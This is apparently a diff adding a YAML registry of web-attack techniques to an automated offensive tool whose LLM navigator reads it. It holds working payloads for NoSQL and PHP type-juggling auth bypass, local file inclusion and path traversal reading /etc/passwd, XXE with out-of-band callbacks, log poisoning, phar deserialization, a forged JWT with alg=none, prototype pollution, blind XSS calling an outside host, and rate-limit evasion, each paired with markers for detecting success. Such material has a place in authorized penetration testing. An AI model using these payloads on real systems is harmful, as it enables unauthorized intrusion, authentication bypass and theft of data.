@@ -1,0 +1,187 @@
+# Declarative attack-technique registry: payloads + detection markers.
+#
+# Adapters read from here instead of hardcoding payload lists, so the "hardcoded" web-attack
+# knowledge is modular, reusable across targets, and readable by the LLM navigator. To grow a
+# capability, add a technique here (or override/extend it in <user config dir>/techniques.yaml) —
+# no Python changes required.
+#
+# Schema:
+#   techniques.<name>:
+#     intent:         intent type the technique serves (matches aiszx.offensive.intents)
+#     description:    human-readable summary
+#     payloads:       ordered list of payloads to try
+#     error_markers:  body substrings that indicate the payload FAILED (negation signal)
+#     markers:        body substrings that indicate the payload SUCCEEDED
+#     detect:         success predicate kind (currently: md5_hash)
+#   {CALLBACK} in a payload is replaced by the adapter with an OOB callback URL.
+
+version: 1
+
+techniques:
+  nosqli_auth_bypass:
+    intent: nosqli_test
+    description: NoSQL authentication bypass via boolean OR breakout
+    payloads:
+      - "admin' || 'a'=='a"
+      - "admin' || '1'=='1"
+      - "admin' || ''=='"
+      - "admin' || 1==1"
+    error_markers:
+      - wrong credentials
+      - wrong password
+      - invalid credentials
+      - access denied
+      - login failed
+      - user not found
+      - incorrect
+      - unauthorized
+      - authentication failed
+
+  nosqli_data_dump:
+    intent: nosqli_test
+    description: NoSQL data dump (record disclosure via $where breakout)
+    payloads:
+      - "'; return '' == '"
+      - "' || 1==1 || '"
+      - "' || 'a'=='a"
+    detect: md5_hash
+
+  lfi_file_read:
+    intent: lfi_test
+    description: Local file inclusion via path traversal (file read)
+    payloads:
+      - ../../../../../../etc/passwd
+      - ....//....//....//....//etc/passwd
+      - /etc/passwd
+    markers:
+      - "root:x:0:0"
+      - "[boot loader]"
+
+  xxe_inband:
+    intent: xxe_test
+    description: XXE in-band (local file disclosure)
+    payloads:
+      - '<?xml version="1.0"?><!DOCTYPE r [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><r>&xxe;</r>'
+      - '<?xml version="1.0"?><!DOCTYPE r [<!ENTITY xxe SYSTEM "file:///c:/windows/win.ini">]><r>&xxe;</r>'
+    markers:
+      - "root:x:0:0"
+      - "[fonts]"
+
+  xxe_oob:
+    intent: xxe_test
+    description: XXE out-of-band (callback)
+    payloads:
+      - '<?xml version="1.0"?><!DOCTYPE r [<!ENTITY xxe SYSTEM "{CALLBACK}">]><r>&xxe;</r>'
+
+  php_filter_chain:
+    intent: lfi_test
+    description: PHP stream-wrapper filter chain (base64 file read / RCE)
+    payloads:
+      - "php://filter/convert.base64-encode/resource=../../../../etc/passwd"
+      - "php://filter/read=convert.base64-encode/resource=/etc/passwd"
+    markers:
+      - "cm9vdDp4OjA6MA=="
+
+  path_traversal_file_read:
+    intent: lfi_test
+    description: Arbitrary file read via path traversal
+    payloads:
+      - "../../../../../../etc/passwd"
+      - "..%2f..%2f..%2f..%2f..%2fetc%2fpasswd"
+      - "%2e%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd"
+    markers:
+      - "root:x:0:0"
+
+  log_poisoning_lfi:
+    intent: lfi_test
+    description: Log poisoning to LFI (inject a PHP marker, include /var/log/*)
+    payloads:
+      - '<?php echo "AISZX_LOG_MARKER"; ?>'
+    markers:
+      - "AISZX_LOG_MARKER"
+
+  mail_poisoning_lfi:
+    intent: lfi_test
+    description: Mail poisoning to LFI (inject a PHP marker, include mail spool)
+    payloads:
+      - '<?php echo "AISZX_MAIL_MARKER"; ?>'
+    markers:
+      - "AISZX_MAIL_MARKER"
+
+  phar_deserialization:
+    intent: deserialization_test
+    description: PHP object injection via phar:// metadata
+    payloads:
+      - "phar://./payload.phar/test.txt"
+      - "phar:///var/www/html/uploads/payload.phar/test.txt"
+      - "compress.zlib://phar://./payload.phar/test.txt"
+
+  type_juggling_bypass:
+    intent: sqli_test
+    description: PHP loose-comparison (==) auth bypass via magic hashes
+    payloads:
+      - "240610708"
+      - "QNKCDZO"
+      - "aabg7XSs"
+      - "0e215962017"
+    error_markers:
+      - "wrong credentials"
+      - "wrong password"
+      - "invalid credentials"
+      - "access denied"
+      - "login failed"
+      - "incorrect"
+      - "unauthorized"
+
+  jwt_none_alg:
+    intent: jwt_test
+    description: JWT alg=none algorithm-confusion bypass
+    payloads:
+      - "eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJ1c2VyIjoiYWRtaW4ifQ."
+    error_markers:
+      - "401"
+      - "unauthorized"
+      - "invalid token"
+
+  prototype_pollution_node:
+    intent: deserialization_test
+    description: Node.js prototype pollution (__proto__ / constructor.prototype)
+    payloads:
+      - '{"__proto__": {"isAdmin": true}}'
+      - '{"constructor": {"prototype": {"isAdmin": true}}}'
+    markers:
+      - "isAdmin"
+
+  blind_xss_oob:
+    intent: xss_test
+    description: Blind/stored XSS confirmed out-of-band
+    payloads:
+      - "<script src={CALLBACK}></script>"
+      - "<img src={CALLBACK}>"
+
+  reset_host_poisoning:
+    intent: ssrf_test
+    description: Password-reset / Host-header poisoning
+    payloads:
+      - "{CALLBACK}"
+
+  rate_limit_header_bypass:
+    intent: bruteforce
+    description: Rate-limit evasion via forwarded-header rotation
+    payloads:
+      - "X-Forwarded-For: 127.0.0.1"
+      - "X-Forwarded-For: 10.0.0.1"
+      - "X-Real-IP: 127.0.0.1"
+      - "X-Client-IP: 127.0.0.1"
+
+  git_dir_exposure:
+    intent: content_discovery
+    description: Exposed .git repository enumeration
+    payloads:
+      - "/.git/config"
+      - "/.git/HEAD"
+      - "/.git/index"
+      - "/.git/objects/"
+    markers:
+      - "[core]"
+      - "ref: refs/heads/"
